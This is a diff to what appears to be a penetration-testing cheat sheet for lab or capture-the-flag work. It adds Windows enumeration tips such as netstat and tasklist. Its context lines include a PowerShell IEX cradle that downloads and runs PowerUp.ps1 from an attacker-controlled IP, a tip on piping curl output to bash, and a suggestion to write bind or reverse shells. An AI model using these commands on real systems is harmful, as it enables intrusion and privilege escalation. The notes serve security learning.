@@ -55,7 +55,8 @@ p.waitFor()
 ```sh
 PowerUp.ps1
 sc qc
-netstat -ano
+netstat -ano (-b option requires admin privileges, but you can compare PIDs from netstat and tasklist. Also with this look for ports that are open that did not appear on the nmap scan) 
+tasklist
 net user
 net localgroups
 systeminfo
@@ -220,6 +221,8 @@ Windows powershell version of wget ex:
 IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
 curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
 base64 encode file, copy contents, then paste where needed
+See if tftp or ftp are running and connect with them
+Write your own files (bind shells or reverse shells)
 ```
 
 ## CMS Exploitation/Info 
